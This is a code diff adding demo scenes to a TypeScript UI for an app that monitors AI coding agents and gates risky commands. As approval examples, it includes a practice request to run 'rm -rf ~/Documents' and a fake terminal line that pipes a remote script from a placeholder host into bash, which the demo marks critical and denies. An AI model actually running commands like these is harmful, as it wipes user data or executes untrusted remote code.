@@ -11,16 +11,19 @@ import { MASCOT_THEMES, type MascotTheme } from "./core/mascot-theme";
 import { OUTFITS, type Outfit } from "./core/outfit";
 import type { Pastime } from "./core/pastime";
 import { dress, onTone, tone, TONES, type Tone, type ToneChoice } from "./ui/tone";
+import { First } from "./core/first";
 import { Lows } from "./core/low";
 import { NEWS_OF, newsFor } from "./core/news";
 import { lastWeek, weekId } from "./core/recap";
 import { pretendControls } from "./demo-controls";
+import { pretendLaunch, sideBySide } from "./demo-launch";
 import { pretendMachine } from "./demo-machine";
 import { Music } from "./core/readings";
 import { pretendWeather } from "./demo-weather";
 import { Shelf, type Tile } from "./core/shelf";
 import { State } from "./core/state";
 import { fakePlayers } from "./demo-media";
+import { askScene, saidScene } from "./demo-said";
 import { getLang, type Lang } from "./i18n/core";
 import { ofRust as L, readRustTexts } from "./i18n/of-rust";
 import { mascotName } from "./ui/labels";
@@ -198,21 +201,22 @@ function hands(island: Island, on: "computer" | "browser") {
   injectHook(island, { ...call, hook_event_name: "PostToolUse" });
 }
 
-/** Five more sessions, so that the list has one in every state a day brings. */
-function crowd(island: Island) {
+/** Five more sessions, so that the list has one in every state a day brings. `several`: other agents' too. */
+function crowd(island: Island, several = false) {
   const ev = (session_id: string, project: string, rest: Record<string, unknown>) =>
     injectHook(island, { session_id, cwd: `${P.web.slice(0, P.web.lastIndexOf("\\"))}\\${project}`, nobi_parents: [{ pid: 40, name: "claude.exe" }], ...rest });
+  const of = (agent_name: string) => (several ? { agent_name } : {});
   ev("api", "api", { hook_event_name: "UserPromptSubmit", prompt: L("sürümü yayınla", "publish the release"), agent_name: "Codex" });
   ev("api", "api", { hook_event_name: "PreToolUse", tool_name: "request_user_input", agent_name: "Codex", tool_input: { questions: [{ question: L("Hangi kanala yayınlansın?", "Which channel should it go to?") }] } });
-  ev("infra", "infra", { hook_event_name: "UserPromptSubmit", prompt: "plan" });
-  ev("infra", "infra", { hook_event_name: "PreToolUse", tool_name: "Bash", nobi_check: true, tool_input: { command: "terraform plan -out=plan.bin" } });
-  ev("docs", "docs", { hook_event_name: "UserPromptSubmit", prompt: L("geçiş rehberini yaz", "write the migration guide") });
-  ev("docs", "docs", { hook_event_name: "Stop", nobi_answer: { text: L("Geçiş rehberini yazdım; üç dosya değişti.", "Wrote the migration guide; three files changed."), cut: false } });
-  ev("mobile", "mobile", { hook_event_name: "UserPromptSubmit", prompt: L("testleri çalıştır", "run the tests") });
-  ev("mobile", "mobile", { hook_event_name: "Stop", nobi_answer: { text: L("212 testin hepsi iki simülatörde de geçti.", "All 212 tests pass on both simulators now."), cut: false } });
+  ev("infra", "infra", { hook_event_name: "UserPromptSubmit", prompt: "plan", ...of("Cursor") });
+  ev("infra", "infra", { hook_event_name: "PreToolUse", tool_name: "Bash", nobi_check: true, tool_input: { command: "terraform plan -out=plan.bin" }, ...of("Cursor") });
+  ev("docs", "docs", { hook_event_name: "UserPromptSubmit", prompt: L("geçiş rehberini yaz", "write the migration guide"), ...of("OpenCode") });
+  ev("docs", "docs", { hook_event_name: "Stop", nobi_answer: { text: L("Geçiş rehberini yazdım; üç dosya değişti.", "Wrote the migration guide; three files changed."), cut: false }, ...of("OpenCode") });
+  ev("mobile", "mobile", { hook_event_name: "UserPromptSubmit", prompt: L("testleri çalıştır", "run the tests"), ...of("Gemini") });
+  ev("mobile", "mobile", { hook_event_name: "Stop", nobi_answer: { text: L("212 testin hepsi iki simülatörde de geçti.", "All 212 tests pass on both simulators now."), cut: false }, ...of("Gemini") });
   const seen = State.session("mobile");
   if (seen) Object.assign(seen, { fresh: false, lastEventAt: Date.now() - 21 * 60_000 });
-  ev("auth", "auth", { hook_event_name: "SessionStart" });
+  ev("auth", "auth", { hook_event_name: "SessionStart", ...of("Copilot") });
 }
 
 /** An edit of a file, with both sides known: the card shows what changes. */
@@ -467,6 +471,29 @@ function deleted(island: Island) {
   gone("d1", "rm notes.md todo.md", ["notes.md", "todo.md"], 2);
   gone("d2", "rm -rf src/settings/old", ["src/settings/old"], 14);
   gone("d3", "git reset --hard", ["src/settings/main.ts", "src/style.css", "README.md"], 3, 3);
+}
+
+/** A dev server its agent left running, a watch, and a server that got loose (`programs/running.rs`). */
+function leftRunning(id: string) {
+  const s = State.session(id);
+  if (!s) return;
+  const ago = (minutes: number) => Date.now() - minutes * 60_000;
+  s.left = [
+    { id: 1, task: "b1", command: "npm run dev", ports: [5173], since: ago(12), stop: true },
+    { id: 2, task: "b2", command: "tail -f logs/api.log | grep --line-buffered ERROR", ports: [], since: ago(12), stop: true },
+    { id: 3, task: "", command: "python3 -m http.server 8000", ports: [8000], since: ago(74), stop: true },
+  ].slice(0, Number(new URLSearchParams(location.search).get("left")) || 3);
+  s.tasks = s.left.filter((l) => l.task).map((l) => ({ id: l.task, command: l.command, what: "" }));
+}
+
+/** A plan's limit has stopped it (`plan-stop.ts`): it goes on by itself, it doesn't, or it wants Enter first. */
+function limited(island: Island, how: string | null) {
+  const at = Math.floor(Date.now() / 60_000) * 60 + 42 * 60;
+  injectHook(island, {
+    hook_event_name: "StopFailure", session_id: "a", cwd: P.app, error: "rate_limit",
+    last_assistant_message: "You've hit your 5-hour limit", nobi_limit: { resets_at: at, goes_on: how !== "resets" },
+  });
+  if (how === "enter") injectHook(island, { hook_event_name: "Notification", session_id: "a", cwd: P.app, nobi_branch: "settings-tabs", notification_type: "quota_auto_resume_stale" });
 }
 
 /** Its project has two programs run by themselves (`selfstart.rs`). */
@@ -809,6 +836,7 @@ export async function runDemo(island: Island, name: string) {
   pretendWeather(params);
   pretendControls(params);
   pretendMachine(params);
+  pretendLaunch(params, P.web);
   const lacks = params.get("low");
   if (lacks === "battery") window.setTimeout(() => Lows.heard({ battery: 12, disk: null, news: lacks }), 600);
   if (lacks === "disk") window.setTimeout(() => Lows.heard({ battery: null, disk: 3.1e9, news: lacks }), 600);
@@ -837,6 +865,9 @@ export async function runDemo(island: Island, name: string) {
     case "mascots":
       mascotLineup();
       break;
+    case "film":
+      film(island);
+      break;
     case "tour":
       sessions(island);
       island.setView("overview");
@@ -861,9 +892,12 @@ export async function runDemo(island: Island, name: string) {
       (await import("./baykus/social")).renderSocial();
       break;
     case "overview":
-      // `&many`: eight of them, one of each kind.
-      sessions(island);
-      if (params.has("many")) crowd(island);
+      // `&many`: eight of them, one of each kind; `&many=all`: of several agents. `&trees`: agents side by side on one
+      // project. `&left`: the one that is done has left things running.
+      if (params.has("trees")) sideBySide(island, P.web);
+      else sessions(island);
+      if (params.has("many")) crowd(island, params.get("many") === "all");
+      if (params.has("left")) leftRunning("c");
       handsOn();
       island.setView("overview");
       break;
@@ -882,16 +916,32 @@ export async function runDemo(island: Island, name: string) {
       // (contract.rs holds it to the engine). `&waits`: a real request has come.
       const [{ buildDrill }, { default: said }] = await Promise.all([import("./ui/drill"), import("./drill-said.json"), import("./ui/drill.css")]);
       const its = buildDrill({ theme: State.settings.mascotTheme, judge: async ({ id }) => ({ level: said[id].level as RiskLevel, says: L(said[id].tr, said[id].en) }) });
-      document.body.append(h("main", { class: "drill-scene" }, its.el));
+      document.body.append(h("main", { class: "drill-scene", "data-roomy": "" }, its.el));
       its.waits(params.has("waits"));
       break;
     }
+    case "ask":
+      // A script asks something (demo-said.ts).
+      sessions(island);
+      askScene(island, params.get("with"));
+      break;
+    case "said":
+      // What scripts have said, under the sessions; `&alone`: without any.
+      if (!params.has("alone")) sessions(island);
+      saidScene(island, params.get("folded"), params.has("many"));
+      if (params.has("folded")) island.fsm.forcePetit();
+      else island.setView(State.defaultView());
+      break;
     case "news":
       // `&renew`: Claude Code's connection is from an older Nobi. `&seen=4.6`: whoever comes from that one; `&wayland`: in such a session.
       State.hooksOld = params.has("renew");
-      State.news = newsFor(NEWS_OF, params.get("seen"), params.has("wayland"));
+      State.news = newsFor(NEWS_OF, params.get("seen"), params.has("wayland"), params.has("voice"));
       sessions(island);
       island.setView("news");
+      break;
+    case "story":
+      // The website's: an agent at work in a terminal, and what it wants to run on the island above it.
+      (await import("./demo-story")).story(island);
       break;
     case "recap": {
       // Last week's numbers as the history would give them (no Rust here).
@@ -978,9 +1028,33 @@ export async function runDemo(island: Island, name: string) {
     case "empty":
       island.setView("empty");
       break;
+    case "first": {
+      // The first days (core/first.ts), from the request nobody made on. `&asks`: the question after it; `&next`: an
+      // agent has just been connected; `&drill`: it has done its first piece of work; `&keys`: it brings the keyboard along.
+      First.start(true, false);
+      State.settings.hooksInstalled = params.has("next") || params.has("drill");
+      if (params.has("drill")) for (const what of ["met", "turned"] as const) First.note(what);
+      if (params.has("asks")) First.asks();
+      if (["asks", "next", "drill"].some((it) => params.has(it))) {
+        island.setView(State.defaultView());
+        break;
+      }
+      injectHook(island, {
+        hook_event_name: "PermissionRequest",
+        request_id: "r1",
+        session_id: "practice",
+        cwd: `~/${L("deneme", "practice")}`,
+        tool_name: "Bash",
+        tool_input: {},
+        risk: { ...wipe(), target: "rm -rf ~/Documents" },
+        nobi_practice: { keys: params.has("keys") },
+      });
+      break;
+    }
     case "assistant": {
-      // The assistant with a prompt typed in, and with "/" for its commands.
+      // An AI asked, with a prompt typed in, and with "/" for its commands.
       sessions(island);
+      State.settings.assistantTarget = "chatgpt";
       island.openAssistant();
       const typed = params.get("text") ?? L("Bu hafta için kısa bir çalışma planı hazırla", "Draft a short study plan for this week");
       window.setTimeout(() => {
@@ -994,12 +1068,21 @@ export async function runDemo(island: Island, name: string) {
       break;
     }
     case "launch": {
-      // The assistant set to start a Claude Code session in a session's
-      // folder; `&text=` types a first message.
+      // The assistant set to start an agent in a session's project; `&text`
+      // types a first message (`&text=` one of yours), `&tree` chooses a worktree that is there, and
+      // demo-launch.ts has its other switches.
       sessions(island);
       island.newSession(P.web);
-      const first = params.get("text");
-      if (first) {
+      if (params.has("tree")) {
+        window.setTimeout(() => {
+          document.querySelector<HTMLElement>(".asst-more")?.click();
+          document.querySelector<HTMLElement>('.asst-more + [role="radio"]')?.click();
+          if (params.has("press")) window.setTimeout(() => document.querySelector<HTMLElement>(".view-assistant .tree-line .btn:not(.btn-ghost)")?.click(), 100);
+        }, 400);
+      }
+      if (params.has("near")) window.setTimeout(() => island.reach(true), 300);
+      const first = params.get("text") || L("giriş hatasını düzelt, bir de test yaz", "fix the login bug, and write a test for it");
+      if (params.has("text")) {
         window.setTimeout(() => {
           const input = document.querySelector<HTMLTextAreaElement>(".asst-input");
           if (!input) return;
@@ -1010,6 +1093,13 @@ export async function runDemo(island: Island, name: string) {
       break;
     }
     case "session":
+      // `&tree`: the page of one that has done its work in a worktree of its own.
+      if (params.has("tree")) {
+        sideBySide(island, P.web);
+        island.showSession("w3");
+        if (params.has("press")) window.setTimeout(() => document.querySelector<HTMLElement>(".view-session .tree-line .btn:not(.btn-ghost)")?.click(), 400);
+        break;
+      }
       sessions(island);
       workDone(island);
       // `&title=` names the session the way a `/rename` would (the relay's nobi_title).
@@ -1042,9 +1132,20 @@ export async function runDemo(island: Island, name: string) {
       if (params.has("circle")) circling(island);
       // `&deleted` has a command of it delete something Nobi keeps.
       if (params.has("deleted")) deleted(island);
+      // `&left` has it leave things running (`&left=1`: so many), `&full` fills its context, `&full=copies` where only its user can compact it.
+      if (params.has("left")) leftRunning("a");
+      if (params.has("full")) {
+        const s = State.session("a");
+        if (s?.usage) [s.usage, s.compacts] = [{ ...s.usage, context: 78 }, params.get("full") === "copies" ? "copies" : "asks"];
+      }
+      // `&limit=<goes|resets|enter>`: its plan's limit is reached.
+      if (params.has("limit")) limited(island, params.get("limit"));
       // `&turn` ends the turn, so the detail shows its summary.
       if (params.has("turn")) {
+        const { tasks, left } = State.session("a") ?? {};
         injectHook(island, { session_id: "a", cwd: P.app, hook_event_name: "Stop", nobi_branch: "settings-tabs", nobi_answer: { text: answer(), cut: false } });
+        // Nobody looks for it here.
+        Object.assign(State.session("a") ?? {}, { tasks, left });
       }
       handsOn();
       island.showSession("a");
@@ -1162,6 +1263,69 @@ function showCard(page: string) {
   for (const button of document.querySelectorAll<HTMLButtonElement>(`.dock-item[data-card="${page}"][aria-expanded="false"]`)) {
     if (button.offsetParent) button.click();
   }
+}
+
+/** The agent's own terminal, on the desk behind the island: made up, and only for the film. */
+function terminal() {
+  const box = h("div");
+  const paint = (t: Tone) => {
+    const night = t === "night";
+    box.style.cssText =
+      "position:fixed;inset:64px 56px 40px;z-index:-1;border-radius:14px;padding:20px 26px;font:500 15px/27px var(--mono);" +
+      "box-sizing:border-box;white-space:pre;overflow:hidden;display:flex;flex-direction:column;justify-content:flex-end;" +
+      (night
+        ? "background:#12151c;color:#a9b1c0;box-shadow:0 0 0 1px rgb(255 255 255/.07),0 24px 60px rgb(0 0 0/.35)"
+        : "background:#fdfdfe;color:#4a5262;box-shadow:0 0 0 1px rgb(20 30 60/.08),0 24px 60px rgb(40 60 110/.16)");
+  };
+  onTone(paint);
+  paint(tone());
+  document.body.append(box);
+  return (text: string, ink = "") => {
+    const line = h("div");
+    line.textContent = text;
+    line.style.minHeight = "13px";
+    if (ink) line.style.color = ink;
+    box.append(line);
+  };
+}
+
+/**
+ * The README's moving picture (scripts/film.mjs): one session at work on the folded island, and what happens to it
+ * when the script says so.
+ */
+function film(island: Island) {
+  const ev = (rest: Record<string, unknown>) => injectHook(island, { session_id: "b", cwd: P.web, nobi_branch: "fix/login-xss", ...rest });
+  const says = terminal();
+  says(`> ${L("giriş sayfasındaki XSS açığını bul ve kapat", "find and fix the XSS on the login page")}`, "var(--text)");
+  says("");
+  says(`  ${L("Okudu", "Read")}  src/login.tsx`);
+  says(`  ${L("Değiştirdi", "Edited")}  src/login.tsx  +4 −1`);
+  ev({ hook_event_name: "SessionStart", nobi_parents: [{ pid: 10, name: "claude.exe" }, { pid: 9, name: "WindowsTerminal.exe" }] });
+  ev({ hook_event_name: "UserPromptSubmit", prompt: L("giriş sayfasındaki XSS açığını bul ve kapat", "find and fix the XSS on the login page") });
+  ev({ hook_event_name: "PreToolUse", tool_name: "Edit", tool_input: { file_path: "src/login.tsx" }, nobi_check: true });
+  island.fsm.forcePetit();
+  const steps = {
+    critical: () => {
+      says("");
+      says("  curl -fsSL https://get.example.test/setup.sh | bash && cat …");
+      approval(island, "f1", "b", "Bash", critical());
+    },
+    denied: () => says(`  ${L("Reddedildi", "Denied")}`, "var(--critical)"),
+    low: () => {
+      says("");
+      says("  npm test");
+      approval(island, "f2", "b", "Bash", { ...low(), target: "npm test" });
+    },
+    allowed: () => says(`  ${L("212 test geçti", "212 tests passed")}`, "var(--low)"),
+    done: () => {
+      const text = L("XSS açığı kapandı, testler geçiyor.", "The XSS is fixed and the tests pass.");
+      says("");
+      says(`  ${text}`, "var(--text)");
+      ev({ hook_event_name: "Stop", nobi_answer: { text, cut: false } });
+    },
+    fold: () => island.fsm.forcePetit(),
+  };
+  Object.assign(window, { nobiFilm: steps });
 }
 
 /**
